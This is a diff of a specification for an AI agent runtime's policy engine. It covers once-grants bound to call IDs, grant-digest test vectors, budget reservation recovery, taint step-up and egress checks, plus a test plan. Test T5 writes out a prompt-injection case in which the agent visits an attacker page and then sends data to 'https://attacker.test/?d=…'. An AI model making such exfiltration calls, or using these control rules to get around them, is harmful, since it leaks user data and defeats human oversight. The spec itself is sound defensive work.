-   `AnyResource` → resource type is `Workspace`;
+   `AnyResource` → resource type is `Workspace`, except that a `SoftBudget` grant's `AnyResource` matches every
+   resource type (rule 2 is likewise skipped for `SoftBudget`, §11.3);
 8. `TaintStepUp`: `run.tainted_at_ms.is_some()`, `g.created_at_ms >= run.tainted_at_ms`, and
    `run.taint ⊆ g.taint_snapshot` (a grant made before taint, or before a new kind of taint arrived, does not count);
 9. `SoftBudget`: `g.soft_threshold >= ob.soft_threshold`.
@@ -1366,9 +1443,13 @@ For each outstanding obligation of the approved call, the decision creates one g
 
 | obligation \ decision | AllowOnce | AllowForRun | AlwaysAllowScoped |
 |---|---|---|---|
-| `RuleAsk` | `Once`, `CallDigest`, uses 1 | `Run`, resource constraint (table below) | `Permanent`, resource constraint, `expires_at = now + grants.permanent_ttl` |
-| `TaintStepUp` | `Once`, `CallDigest`, `taint_snapshot` | `Run`, resource constraint, `taint_snapshot` | capped to `Run` (shown on the card) |
-| `SoftBudget` | `Once`, `CallDigest`, threshold | `Run`, `AnyResource`-style match for every action, threshold | capped to `Run` |
+| `RuleAsk` | `Once{run_id, call_id: approval.call_id}`, `CallDigest`, uses 1 | `Run`, resource constraint (table below) | `Permanent`, resource constraint, `expires_at = now + grants.permanent_ttl` |
+| `TaintStepUp` | `Once{run_id, call_id: approval.call_id}`, `CallDigest`, `taint_snapshot` | `Run`, resource constraint, `taint_snapshot` | capped to `Run` (shown on the card) |
+| `SoftBudget` | `Once{run_id, call_id: approval.call_id}`, `CallDigest`, threshold | `Run`, `AnyResource`-style match for every action, threshold | capped to `Run` |
+
+A once grant is bound to the approved call by `call_id` as well as by `CallDigest`. Two calls with identical
+arguments and binding have the same digest (spec 16 §7.5 computes it without the call id), so the digest alone would
+let a sibling call use the grant (§11.2 rule 5).
 
 `SoftBudget` grants use `action` = the call's action but rule 2 of §11.2 is skipped for `SoftBudget` (a budget
 approval covers the run, not one action).
@@ -1386,8 +1467,8 @@ Resource constraints:
 | action | AllowForRun | AlwaysAllowScoped |
 |---|---|---|
 | `http_get`, `http_mutate` | `Origin{origin, methods: None, handle}` | `Origin{origin, methods: Some({method}), handle}` |
-| `browser_read`, `browser_interact` | `Origin{frame origin}` | `Origin{frame origin}` |
-| `browser_secret_fill` | `HandleAtOrigin` | `HandleAtOrigin` |
+| `browser_read`, `browser_interact` | `Origin{frame origin}` (not offered when the origin is `null`, §4.2) | `Origin{frame origin}` (not offered when the origin is `null`, §4.2) |
+| `browser_secret_fill` | `HandleAtOrigin` (not offered when the origin is `null`, §4.2) | `HandleAtOrigin` (not offered when the origin is `null`, §4.2) |
 | `workspace_exec` | `Binary{name: "sh"}` (covers every command of the run; `Warning::InterpreterBinary`) | NOT offered |
 | `workspace_read`, `workspace_write` | `PathPrefix{parent dir}` | `Path{path}` |
 | `memory_write`, `memory_read` | `MemoryScope{scope}` | `MemoryScope{scope}` |
@@ -1412,6 +1493,9 @@ pub fn grants_for_decision(approval: &ApprovalRecord, decision: &Decision, by: A
 
 pub enum DecisionError { NotOffered { decision: &'static str }, AlreadyDecided, Expired, DigestMismatch }
 ```
+
+`grants_for_decision` returns `DecisionError::NotOffered` for `AllowOnce` when `approval.call_id` is `None`.
+Egress and budget approvals have no call, and AllowOnce is not offered for them anyway (§11.3).
 
 The grants are inserted in the same transaction that moves the approval from pending to decided (spec 13
 `decide_approval`, compare-and-swap on status). That transaction changes only the `approvals` row and inserts the
@@ -1439,6 +1523,7 @@ pub trait GrantStore: Send + Sync {
     /// While the vault is sealed: Ok(empty).
     async fn candidates(&self, q: &GrantQuery) -> Result<Vec<Grant>, StoreError>;
     /// Atomically decrements uses_remaining 1 → 0 for every id; fails without change if any is already 0.
+    /// Each id must be a once grant whose `call_id` equals `call`; otherwise it fails without change.
     async fn consume_once(&self, ids: &[GrantId], call: CallId, now_ms: i64) -> Result<(), ConsumeError>;
     async fn revoke(&self, id: GrantId, by: ActorId, reason: &str, now_ms: i64) -> Result<bool, StoreError>;
     async fn list(&self, filter: &GrantFilter) -> Result<Vec<Grant>, StoreError>;
@@ -1464,8 +1549,8 @@ PostgreSQL stores a grant without loss, so a round trip through `daromadar-store
 | `action` | `cedar_action` | `PolicyAction::cedar_name` |
 | `taint_snapshot` | `taint_snapshot integer` | NOT NULL iff `obligation_kind = 'taint_step_up'`; `TaintSet` bits (§10.1) |
 | `soft_threshold` | `soft_threshold bigint` | NOT NULL iff `obligation_kind = 'soft_budget'` |
-| `uses_remaining` | `uses_remaining integer` (`1`, `0` or NULL), `consumed_by_call_id` | `Some(1)` only for scope `once`; `consume_once` is `SET uses_remaining = 0, consumed_by_call_id = $call WHERE uses_remaining = 1` |
-| `scope` | `scope`, `run_id` | `once`/`run` carry `run_id`; `permanent` has none |
+| `uses_remaining` | `uses_remaining integer` (`1`, `0` or NULL), `consumed_by_call_id` | `Some(1)` only for scope `once`; `consume_once` is `SET uses_remaining = 0, consumed_by_call_id = $call WHERE uses_remaining = 1 AND once_call_id = $call` |
+| `scope` | `scope`, `run_id`, `once_call_id` | `once`/`run` carry `run_id`; `once_call_id` NOT NULL iff scope `once`; `permanent` has neither |
 | `created_by` / `created_from_approval` | `granted_by_actor_id` / `source_approval_id` | immutable after insert (covered by `grant_digest`) |
 | — | `grant_digest bytea`, `control_mac bytea` | §9.5; both written at insert, checked on every `candidates()` read |
 
@@ -1512,6 +1597,7 @@ is not a column: it is `Some(1)` iff scope is `once` (the `uses_remaining` value
 | 15 | `Uuid` | `grant_id` |
 | 16 | `Uuid` | `created_by` (`granted_by_actor_id`, the deciding actor) |
 | 17 | opt `Uuid` | `created_from_approval` (`source_approval_id`) |
+| 18 | opt `Uuid` | `once_call_id` (`GrantScope::Once.call_id`; present iff scope `once`) |
 
 Test vector GD1 (`crates/daromadar-policy/testdata/grant_digest/gd1.hex`): workspace
 `0190a0a0-0000-7000-8000-000000000001`, actor and `created_by` `…0002`, `rule_ask`, rule `bal-http-mutate`, action
@@ -1527,6 +1613,25 @@ threshold or max uses, `grant_id` `…0003`, approval `…0004`. Encoding: 324 b
 076D6574686F647307000000010600000004504F5354000000066F726967696E060000001668747470733A2F2F6170692E6C696E6561
 722E61707008000000097065726D616E656E740A000000080000019B76DAA8000B000000080000019D465700000F000000100190A0A0
 00007000800000000000000310000000100190A0A000007000800000000000000211000000100190A0A0000070008000000000000004
+```
+
+GD1 is a permanent grant, so tag 18 is absent and its bytes are unchanged.
+
+Test vector GD2 (`testdata/grant_digest/gd2.hex`), a once grant: workspace, actor, `created_by`, rule, action,
+`grant_id` and approval as GD1; constraint `{"kind":"call_digest","digest":"0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef"}`;
+scope `once`, run `0190a0a0-0000-7000-8000-000000000005`, `created_at_ms = 1767225600000`, no expiry, no taint
+snapshot or threshold, `max_uses = 1`, `once_call_id` `…0006`. Encoding: 384 bytes; SHA-256
+`c7929e639219b6343c7295f6fa317a44458ae42ac232d5ae8bb8220855254e40`. Hex:
+
+```text
+4452434E0100000000126461726F6D616461722E6772616E742E763101000000100190A0A00000700080000000000000010200000010
+0190A0A0000070008000000000000002030000000872756C655F61736B040000000F62616C2D687474702D6D7574617465050000000B
+687474705F6D7574617465060000000B63616C6C5F646967657374070000006C08000000020000000664696765737406000000403031
+323334353637383961626364656630313233343536373839616263646566303132333435363738396162636465663031323334353637
+3839616263646566000000046B696E64060000000B63616C6C5F64696765737408000000046F6E636509000000100190A0A000007000
+80000000000000050A000000080000019B76DAA8000E00000004000000010F000000100190A0A0000070008000000000000003100000
+00100190A0A000007000800000000000000211000000100190A0A000007000800000000000000412000000100190A0A0000070008000
+000000000006
 ```
 
 ## 12. Budgets
@@ -1583,8 +1688,20 @@ reads them in one statement.
 pub struct ReserveRequest { pub reservation_id: ReservationId, pub run_id: RunId,
                             pub turn_id: Option<TurnId>,  // None for auxiliary calls (tribunal, compaction; spec 12 D-10)
                             pub attempt: Option<u32>,     // Some iff turn_id is Some
+                            /// Some iff turn_id is None; the durable operation key of an auxiliary call:
+                            /// `compact:<n>` for compaction before turn n, `tribunal:approval:<approval_id>` or
+                            /// `tribunal:plan:<message_id>` for a tribunal reviews step; shared by every reviewer
+                            /// of one step.
+                            pub aux_key: Option<AuxKey>,
                             pub provider: ProviderId, pub tokens: u64,
                             pub hard_limit: u64, pub now_ms: i64 }
+/// Validated string newtype; one of the three `aux_key` formats above (anything else is rejected at construction).
+pub struct AuxKey(String);
+pub enum OrphanScope {
+    Attempt { turn_id: TurnId },
+    Aux { run_id: RunId, aux_key: AuxKey, live: Vec<ReservationId> },
+    AllOpen,
+}
 pub enum ReserveOutcome { Reserved { view: BudgetView }, Rejected { view: BudgetView } }
 pub struct ChargedUsage { pub charged_tokens: u64, pub cache_read_input_tokens: Option<u64>, pub source: UsageSource }
 // UsageSource { Reported, Derived, Unavailable } is daromadar_types::usage::UsageSource (brief §10), not redefined here.
@@ -1600,8 +1717,12 @@ pub trait BudgetStore: Send + Sync {
         -> Result<ReconcileOutcome, StoreError>;
     /// open → released (the turn never started).
     async fn release(&self, id: ReservationId, now_ms: i64) -> Result<(), StoreError>;
-    /// Crash recovery: every open reservation of the run → charged_unknown (charged = reserved).
-    async fn settle_orphans(&self, run_id: RunId, now_ms: i64) -> Result<BudgetView, StoreError>;
+    /// Crash recovery. `Attempt`: the open reservation of that abandoned attempt only. `Aux`: open reservations of
+    /// that run and key whose id is not in `live`. `AllOpen`: every open reservation of every run; called only by the
+    /// startup reconciler before the zaamin worker starts and before any `try_reserve` of this process (one `serve`
+    /// per database, spec 09 startup step 6, so none is live). Each matched row → `charged_unknown`
+    /// (charged = reserved); each run with at least one settled row gets `consecutive_unknown_usage` +1 once per call.
+    async fn settle_orphans(&self, scope: OrphanScope, now_ms: i64) -> Result<Vec<BudgetView>, StoreError>;
     /// `cfg` supplies `max_consecutive_tool_errors` for the breaker-open fact (§12.6).
     async fn record_tool_outcome(&self, run_id: RunId, o: ToolOutcomeClass, cfg: &BudgetConfig)
         -> Result<BudgetView, StoreError>;
@@ -1619,20 +1740,23 @@ to a terminal state; a counter reaching its hard limit → `budget.breaker_open`
 
 Reservation states (`daromadar.budget_reservations`, spec 13 DDL; one row per reservation):
 
-| state \ event | reconcile(usage) | release | settle_orphans | 
+| state \ event | reconcile(usage) | release | settle_orphans(scope) |
 |---|---|---|---|
 | `open` | `reconciled` (charged = usage) | `released` (charged = 0) | `charged_unknown` (charged = reserved) |
 | `reconciled` / `released` / `charged_unknown` | no-op (idempotent) | no-op | no-op |
 
 One reservation per turn ATTEMPT: spec 12 calls `try_reserve` once when it begins attempt k of turn n, with a fresh
-`reservation_id`, and never reuses the reservation of an earlier attempt. Before attempt k+1 starts, spec 12's crash
-recovery calls `settle_orphans(run)`, which moves the crashed attempt's still-`open` reservation to `charged_unknown`
-(charged = reserved) and increments `consecutive_unknown_usage`, so a crash is charged exactly like a turn whose usage
-is unknown (brief §10, spec 13 §11). `reservation_id` idempotency covers retries of the same call, not new attempts.
+`reservation_id`, and never reuses the reservation of an earlier attempt. Before attempt k+1 starts, spec 12 calls
+`settle_orphans(Attempt { turn_id })` for each abandoned attempt. Each auxiliary step first calls
+`settle_orphans(Aux { .. })` for its key. At startup the reconciler calls `settle_orphans(AllOpen)` once, whether or
+not the run has an open attempt. A run-wide sweep is never used while this process may hold live reservations. Each
+settled reservation moves from `open` to `charged_unknown` (charged = reserved) and its run's
+`consecutive_unknown_usage` increments, so a crash is charged exactly like a turn whose usage is unknown (brief §10,
+spec 13 §11). `reservation_id` idempotency covers retries of the same call, not new attempts.
 The reservation amount is `max(reserve_tokens_per_turn, charged tokens of the run's previous turn, caller's
 estimate)`. Auxiliary model calls (tribunal members and compaction summaries, spec 12 D-10) reserve one reservation
-each against the run they serve, with `turn_id = None`. The PostgreSQL implementation performs
-`try_reserve` in one transaction that locks the run row (`SELECT … FOR UPDATE` on `daromadar.runs`), sums open
+each against the run they serve, with `turn_id = None` and with `aux_key` set (format above). The PostgreSQL
+implementation performs `try_reserve` in one transaction that locks the run row (`SELECT … FOR UPDATE` on `daromadar.runs`), sums open
 reservations and used tokens, and inserts the reservation; `MemBudgetStore` uses one mutex per run. Both pass
 `daromadar_policy::assert_budget_store_contract!`.
 
@@ -1738,13 +1862,14 @@ pub struct ApprovalSummary {
     pub expires_at_ms: i64,
 }
 pub fn summarize(eval: &Evaluation, req: &PolicyRequest, args: &NormalisedArgs, run: &RunPolicyState,
-                 cfg: &ApprovalConfig, now_ms: i64) -> ApprovalSummary;
+                 cfg: &ApprovalConfig, now_ms: i64, scrub: &dyn Fn(&str) -> String) -> ApprovalSummary;
 ```
 
 For `tool` approvals, `label` is the `title` and `args_summary` the `details` lines of the handler's
 `ToolHandler::summary` output (spec 16 §7.3; that type, `daromadar_tools::ApprovalSummary`, is the handler's raw
-text, not this card). All argument text passes through the vault scrubber (spec 04 `tijori_core::Scrubber`) before it
-is stored on the card; HTTP bodies are shown
+text, not this card). All argument text passes through `scrub` before truncation and hashing; the runtime supplies a
+closure over spec 04's `tijori_core::Scrubber` (re-exported by daromadar-tools), because daromadar-policy depends on
+daromadar-types only (spec 00 row 20). HTTP bodies are shown
 as size + SHA-256 prefix + the first 500 scrubbed characters. Text that originated from untrusted content is marked
 as such and escaped by the console (spec 09). `Warning::Unattended` is set when `RunPolicyState::unattended()` is true
 (scheduled and followup runs). The tribunal's verdict never approves anything (brief §7).
@@ -1815,7 +1940,9 @@ Procedure (spec 12 implements it for both the inline path and `execute_stored_in
 1. Re-bind: call the tool handler's `bind` again with the STORED normalised arguments (spec 16 §7.3), giving a fresh
    binding (resolved URL origin, browser tab + frame origin and `document_id` (spec 06 §14), normalised path).
 2. Recompute `call_digest` from the stored normalised arguments and the fresh binding. Build `inp` with that digest,
-   the fresh binding, fresh `RunPolicyState`, a fresh `BudgetView` and freshly loaded candidate grants.
+   the fresh binding, the approval's `call_id`, fresh `RunPolicyState`, a fresh `BudgetView`, freshly loaded
+   candidate grants and `execution_recheck = true` (the only place that sets it, §5.2; it lets the once grant of
+   this call match, §11.2 rule 5).
 3. Compare and retry. The claiming compare-and-swap of step 5 that makes this process the single executor
    (`allowed → executing` / `approved → executing`, spec 13 §12 `transition_call(.., Executing { consume_once,
    basis, .. })`) carries the evaluation's basis, `RecheckBasis { run_taint: TaintSet, tainted_at_ms: Option<i64>,
@@ -1848,7 +1975,8 @@ Procedure (spec 12 implements it for both the inline path and `execute_stored_in
    and never results from a re-check.
 
 The window between step 1 (I/O, outside the transaction) and the handler's first action remains for the binding;
-browser Effect handlers re-verify the bound frame origin and document as their first action (spec 16) and fail the call when it
+browser Effect handlers re-verify the top origin, the bound frame origin (focused frame origin for
+browser_press_key) and `document_id` as their first action (spec 16 §9.4) and fail the call when any of them
 changed. Spec 12's `approval_settle` step only handles expiry and rejection; it never decides that an approved call
 may run.
 
@@ -1900,7 +2028,9 @@ pub enum ConnVerdict { Allow { evaluation: Evaluation },
 It runs the §5 algorithm with `action = egress_connect`, the `Connection` binding, and `ip` set to the address that
 will actually be dialled — after DNS resolution and immediately before connect, so a name cannot switch to a private
 address after the check [research: priorart A1b]. The caller evaluates once per dial candidate and dials only
-candidates that got `Allow` (spec 06 §6.6). The proxy sees the host name even for HTTPS CONNECT ("the hostname
+candidates that got `Allow` (spec 06 §6.6). For spec 06's HttpClient this happens for every request and every
+followed hop, on a connection used by that request only (spec 06 §7.1); no pooled or multiplexed connection carries
+a request that was not itself evaluated. The proxy sees the host name even for HTTPS CONNECT ("the hostname
 of the target URL is sent to the proxy server in the clear" [research: sandbox Q3e]); methods and paths are visible
 only for plain-HTTP requests. The policy gate sits at the egress boundary, outside the agent's process, as in Meta's
 Sentinel [research: priorart A5]. Benchmark target for `evaluate_connection` p99 on the dev machine (Intel Mac, brief
@@ -1925,7 +2055,9 @@ http_method, provider_origin, operator_allowlisted: allow_rule.is_some() }`. The
 `host`, `port`, `ip`, `operator_allowlisted`, `http_method` when present, `provider_origin` for source `provider`,
 plus the run facts). Spec 06's own facts (`sandbox_kind`, `via`, trusted-set membership) are not context attributes:
 `sandbox_kind` is `source`, `via` is the presence of `http_method`, and `destination_trusted` is computed here from
-`RunPolicyState.trusted_origins` (§10.4). `ConnVerdict` maps to spec 06's `ConnectDecision`: `Allow` → `Allow {
+`RunPolicyState.trusted_origins`, `workspace_origins` and the active `PolicyConfig.trust` (§10.4; `[trust].origins`
+counts only for source `workspace`). `EvalInput.execution_recheck` is `false` for every connection check.
+`ConnVerdict` maps to spec 06's `ConnectDecision`: `Allow` → `Allow {
 rule_ids }`; `Refuse` with an `Ask` evaluation → `Ask { reason }`; `Refuse` with a `Deny` evaluation → `Deny { reason
 }`; the `reason` strings are those of §13.6.
 
@@ -1948,7 +2080,7 @@ without a card.
 
 | source | guardrails | preset/user rules | taint step-up |
 |---|---|---|---|
-| `workspace` (any process in the workspace container) | yes | yes | yes, unless the origin is in the trusted host set or the run's `workspace_origins` (§10.4) |
+| `workspace` (any process in the workspace container) | yes | yes | yes, unless the origin is in the trusted host set, `[trust].origins` (class 3w) or the run's `workspace_origins` (§10.4) |
 | `browser` (page loads and sub-resources) | yes | yes | no (resolution B12) |
 | `daemon_tool` (the `http_request` tool's own connection) | yes | yes | no (already checked as `http_get`/`http_mutate` at dispatch) |
 | `provider` (`api:*` provider traffic inside a run) | yes, with the provider exemption of §7.1 | yes | no |
@@ -1987,7 +2119,7 @@ redirect following exists only for `ModelDownload`, whose every hop must stay in
   | control rows re-MAC'd after a host-root rotation (§9.5) | `control.mac_rekeyed` | `table` (`ControlTable` name), `rows` (count rewritten); one per table, in that table's `remac_rows` transaction, written by `daromadar-daemon` through spec 13's `ControlStore` (no `PolicyAuditFact`); spec 08 §4.4 row (write class sys/tx: one transaction spans every workspace's rows) |
   | once-grant consumed (§13.4 step 5) | `grant.consumed` | `grant_id`, `call_id`; same transaction as `tool_call.executing` |
   | policy version activated (§9.2) | `policy.activated` | recorded by `PolicyVersionStore::record_and_activate` in its transaction; payload in §9.2 step 2 |
-  | reservation created (`BudgetStore::try_reserve`, §12.3) | `budget.reserved` | `reservation_id`, `turn_id`, `turn_no` (read by the store from the turn row), `attempt`, `provider_id`, `tokens`; only when a row is inserted. For an auxiliary reservation (`turn_id = None`) the three turn fields are absent |
+  | reservation created (`BudgetStore::try_reserve`, §12.3) | `budget.reserved` | `reservation_id`, `turn_id`, `turn_no` (read by the store from the turn row), `attempt`, `provider_id`, `tokens`, `aux_key?` (present iff the turn fields are absent); only when a row is inserted. For an auxiliary reservation (`turn_id = None`) the three turn fields are absent and `aux_key` is present |
   | reservation closed (`reconcile`, `release`, `settle_orphans`) | `budget.reconciled` | one per reservation moved out of `open`: `reservation_id`, `state` (`reconciled`\|`released`\|`charged_unknown`), `charged_tokens`, `cache_read_input_tokens?`, `usage_source` (`unavailable` for `released` and `charged_unknown`), `soft_crossed?`, `hard_reached` |
   | hard limit reached | `budget.breaker_open` | `kind` (`run_tokens`\|`turns`\|`consecutive_tool_errors`\|`unknown_usage`, the `BudgetKind` names), `value`, `limit`; run in the header. Recorded once, in the transaction whose counter update first meets the limit: `record_tool_outcome` (`consecutive_tool_errors`), `reconcile` / `settle_orphans` (`run_tokens` when `hard_reached` becomes true, `unknown_usage`). `turn_count` is advanced by spec 13's `end_turn`, not by `BudgetStore`, so spec 12 supplies the `turns` event in that call's `Emit` |
   | breaker reset (§12.6) | `budget.breaker_reset` | `kind`; recorded by `reset_error_breaker` |
@@ -2001,7 +2133,8 @@ redirect following exists only for `ModelDownload`, whose every hop must stay in
   /// MemBudgetStore and MemPolicyVersionStore append them to a list that the contract macros read (`facts()`).
   pub enum PolicyAuditFact {
       BudgetReserved { reservation_id: ReservationId, run_id: RunId, turn_id: Option<TurnId>,
-                       attempt: Option<u32>, provider: ProviderId, tokens: u64 },                 // budget.reserved
+                       attempt: Option<u32>, aux_key: Option<AuxKey>, provider: ProviderId,
+                       tokens: u64 },                                                             // budget.reserved
       BudgetReconciled { reservation_id: ReservationId, run_id: RunId, state: ReservationState, charged_tokens: u64,
                          cache_read_input_tokens: Option<u64>, usage_source: UsageSource,
                          soft_crossed: Option<u64>, hard_reached: bool },                         // budget.reconciled
@@ -2023,7 +2156,9 @@ redirect following exists only for `ModelDownload`, whose every hop must stay in
   `"30d"`; both `daromadar.toml [suggest]`, §13.3), produce a `Suggestion { rule_toml: String, evidence: Vec<ApprovalId> }` containing an `allow` rule with
   `overrides` for the asking rule and the narrowest conditions seen (exact domains/paths/methods; never `binaries`,
 which cannot narrow a shell command, §4.2). Also
-  suggested: `[trust].origins` entries for origins that raised repeated `TaintStepUp` approvals. Suggestions are shown
+  suggested: `[trust].origins` entries for origins that raised repeated workspace-CONNECT `TaintStepUp` approvals,
+  and `[trust].tool_origins` entries for origins that raised repeated `http_get`/`browser_read` `TaintStepUp`
+  approvals. Suggestions are shown
   in the console and by `daromadar policy suggest`; they are never applied automatically. Applying one means the owner
   edits `policy.toml` (or uses the console's apply button, which shows the diff, requires re-authentication and
   creates a new policy version through §9.2).
@@ -2050,8 +2185,13 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
 - S3 feature `dev-tools`: without it, `dev_effect` in `policy.toml` → `UnknownAction` and `schema_text()` lacks the
   action; with it, the action is declared, both presets give `Deny(NoPermit)` for it, an `ask` rule on it gives
   `Ask[RuleAsk]`, a tainted run adds `TaintStepUp`, and the policy hash differs from the release build's.
-- C1 compiler: each condition key alone and combined produces the §6.4 form (snapshot per case); escaping of `"` and
-  `\` in reasons.
+- C1 compiler: each condition key alone and combined produces the §6.4 form (snapshot per case); escaping of `"`,
+  `\`, newline and tab in reasons. Paths: `/w/d/**` matches `/w/d` and `/w/d/x` but not `/w/dx`; a forbid on
+  `/workspace/s/**` denies `workspace_grep` with base `/workspace` and base `/workspace/s` but not base
+  `/workspace/t`; an allow on `/workspace/s/**` does not permit grep on `/workspace`; a forbid/ask rule with `paths`
+  loads with `PathsNotExclusive` unless `workspace_exec` is forbidden or asked.
+- N1 normalisation (§4.4): `https://[2001:db8::1]:8443` ≠ `https://[2001:db8::1:8443]`; a CONNECT
+  `[2001:db8::1]:443` → `https://[2001:db8::1]`, with `host` fact `2001:db8::1`.
 - C2 compile errors, one test each: unknown key, bad version, invalid/duplicate/reserved rule id, unknown action,
   condition not applicable, bad domain/path/handle/method pattern, missing reason, override of a forbid/guardrail/
   missing id, override on a non-allow rule, disabling a guardrail, soft threshold ≥ max, a `[guardrails]
@@ -2072,9 +2212,12 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
   (`startup`, `cli`, `console`, `api`, `sighup`) and the previous hash; re-activating an older stored hash records one;
   reloading the hash that is already active records none; `--dry-run` records none; `preset = "none"` is reported as
   `custom`.
-- V3 sealed vault (§9.5), with a test `ControlMacKey` that can be sealed: boot sealed with valid files → the
-  `builtin_balanced` snapshot is active, its row has `control_mac` NULL and is labelled built-in; boot sealed with a
-  broken file → `Unavailable`; `reload` while sealed → `VaultSealed`, nothing recorded, previous snapshot kept;
+- V3 sealed vault (§9.5), with a test `ControlMacKey` that can be sealed: boot sealed with files equal to the
+  built-in → the `builtin_balanced` snapshot is active, `sealed_hold()` false, its row has `control_mac` NULL and is
+  labelled built-in; boot sealed with `preset = "strict"` or an extra forbid → the built-in row is recorded,
+  `sealed_hold()` true and `evaluate` of an otherwise-allowed call returns `Deny(PolicyUnavailable)` (sealed_hold); a
+  sealed `reload` of a changed file → `VaultSealed`, nothing recorded, hold set; unseal clears the hold; boot sealed
+  with a broken file → `Unavailable`; `reload` while sealed → `VaultSealed`, nothing recorded, previous snapshot kept;
   unseal → the file policy is recorded with a MAC and activated with `source = startup`; seal again → the file
   policy stays active; a stored row whose `cedar_text` was altered → `MacStatus::Invalid`, `explain` says
   "unverified", one `ControlMacInvalid` fact. `version_digest` is stable and changes with every covered column.
@@ -2083,7 +2226,7 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
   previous key's verification and the new key's MAC verify `Valid` under the new key and the grant still
   discharges; a wrong-MAC grant left untouched stays `Invalid`; during the switch `verify` gives `KeyUnavailable`
   and `candidates()` is empty; without the re-MAC both rows are `Invalid` under the new key.
-- E1 truth table §5.3: one test per row (rows 1–18).
+- E1 truth table §5.3: one test per row (rows 1–20).
 - E2 forbid beats everything: for each guardrail, a request satisfying it with every grant kind present and a
   matching plain permit and user allow rule → `Deny(Forbidden)`.
 - E3 Deny reasons: forbid-caused Deny lists the forbid ids (pins Probe on `reason()`); no-permit Deny lists none.
@@ -2095,7 +2238,10 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
 - E7 `unattended`: `true` for `scheduled` and `followup`, `false` for `interactive` and `api`; a rule
   `triggers = ["followup"]` and a raw-Cedar `context.unattended` rule both match a followup run.
 - G1 grant scope mismatch: other workspace, other actor, other action, other run, other origin, other method, other
-  handle, path outside prefix, digest differs, revoked, expired, uses exhausted → not discharged.
+  handle, path outside prefix, digest differs, revoked, expired, uses exhausted → not discharged; a once grant for
+  another `call_id` (same digest), or the call's own once grant outside the §13.4 re-check (`execution_recheck =
+  false`) → not discharged. A `SoftBudget` `AnyResource` Run grant discharges SoftBudget on `http_get`,
+  `workspace_read` and `memory_read`.
 - G2 guardrail IP, driven by `daromadar_types::netblocks`: for every row, an address inside it is denied by the forbid
   of its class (`guard-blocked-ip`, `-loopback`, `-private`); `::1` is decided by the loopback forbid, not by `::/96`;
   an IPv6 address outside `2000::/3` and not in a listed row is denied; IPv4-mapped IPv6 is normalised to IPv4 first;
@@ -2108,9 +2254,13 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
 - G4 `grants_for_decision`: shape table §11.3 for each obligation × decision × approval kind; capping of
   TaintStepUp/SoftBudget to run scope; AlwaysAllowScoped refused for `workspace_exec`, interpreter binaries,
   `schedule_manage` and `dev_effect`; AllowOnce not offered for egress cards; budget kind offers AllowForRun and Deny
-  only; Deny creates no grant.
+  only; Deny creates no grant; for a browser call whose resource or frame origin is `null`, only AllowOnce and Deny
+  are offered, and a hand-built `Origin{null}` / `HandleAtOrigin{.., null}` grant never matches (§4.2, §11.2 rule 7);
+  `browser_back` binds to the `back_target` origin, and a back target equal to the current top origin opens no
+  destination.
 - G5 `assert_grant_store_contract!` against `MemGrantStore`: insert, candidates filtering, consume_once exactly once
-  under concurrent callers, revoke; plus a round-trip case per `GrantConstraint` kind (§11.6): insert, read back
+  under concurrent callers, consume_once with a `call` other than the grant's `once_call_id` (or on a non-once grant)
+  fails without change, revoke; plus a round-trip case per `GrantConstraint` kind (§11.6): insert, read back
   through `candidates()`, and assert `matches()` gives the same answer as on the inserted value for a table of
   near-miss requests (other method, other handle, child path for an exact `Path` grant, sibling path for a
   `PathPrefix` grant, `dir` + `"x"` prefix trick, other scope, other op, wider taint for a TaintStepUp snapshot, a
@@ -2120,16 +2270,22 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
   records one `ControlMacInvalid`; with the key sealed `insert` fails with `KeyUnavailable`, `candidates()` is empty
   (the evaluation becomes `Ask`), and `revoke` succeeds; changing only `uses_remaining` or `revoked_at_ms` does not
   fail the MAC (documented residual risk).
-- G6 `grant_digest`: GD1 byte-exact and digest-exact (§11.6); changing any covered field changes the digest; mutable
+- G6 `grant_digest`: GD1 and GD2 byte-exact and digest-exact (§11.6); changing any covered field changes the digest; mutable
   fields (`use_count`, revocation) do not; `methods` order does not.
 - T1 taint sources table §10.1, one test per row; T2 taint never shrinks; T3 trusted host set: owner URLs, `--trust`,
-  skill domains, `[trust]` included; a model-directed origin whose own call added taint is NOT included; post-taint
+  skill domains, `[trust].tool_origins` included; `[trust].origins` not included for http_get/browser_read; a
+  model-directed origin whose own call added taint is NOT included; post-taint
   contacted origins and browser sub-resources excluded; bare domains in task text not extracted.
 - T4 step-up set: each action × tainted/untainted × trusted/untrusted destination × vault handle; browser snapshot
   of an untrusted already-loaded page does not step up; `egress_connect` from browser does not step up.
 - T5 first-origin injection (spec 14 SEC-INJ-02): untainted run, `browser_navigate https://attacker.test/` (result
   taints the run with `BROWSER | WEB`, origin not added to the trusted set), then `http_request GET
   https://attacker.test/?d=…` → `Ask[TaintStepUp]`; the same with `http_request` as the first call.
+- T5b registry origins are workspace-only (§10.4 class 3w): with the default policy and an untainted run,
+  `http_request GET https://github.com/a/b/issues/1` taints the run. Then `http_request GET https://github.com/x/y?d=…`
+  → `Ask[TaintStepUp]`, `browser_navigate https://github.com/x` → `Ask[TaintStepUp]`, and a workspace CONNECT to
+  `https://github.com` → `Allow` (class 3w). In strict, an untainted `http_request GET https://pypi.org/` matches
+  `str-net-read-new` (Ask) and a workspace CONNECT to it matches `str-egress-ws-trusted`.
 - T6 derived runs: a Followup run, a continuation run and a run fired by a schedule created by a tainted run start
   with the parent's taint and trusted set, `tainted_at_ms` = creation time; a TaintStepUp grant from the parent run
   does not discharge in the child; `workspace_origins` starts empty.
@@ -2141,7 +2297,9 @@ Fast tier (`cargo nextest run -p daromadar-policy --lib`; no I/O; fixtures inlin
   GET https://example.org/` in the same run → `Ask[TaintStepUp]` (class 5 is workspace-only); strict preset:
   `str-egress-ws-trusted` matches a class-5 origin.
 - T8 default `[trust].origins`: omitting the key yields exactly the eleven package-registry origins of §6.1 (each a
-  normalised origin, part of the policy hash); `origins = []` yields none.
+  normalised origin, part of the policy hash); `origins = []` yields none. An omitted `tool_origins` yields an empty
+  set; `tool_origins = ["https://github.com"]` loads with the `TRUST_SHARED_HOST` warning; `null` in `origins` or
+  `tool_origins` (or `--trust null`) is rejected (`TrustOrigin`).
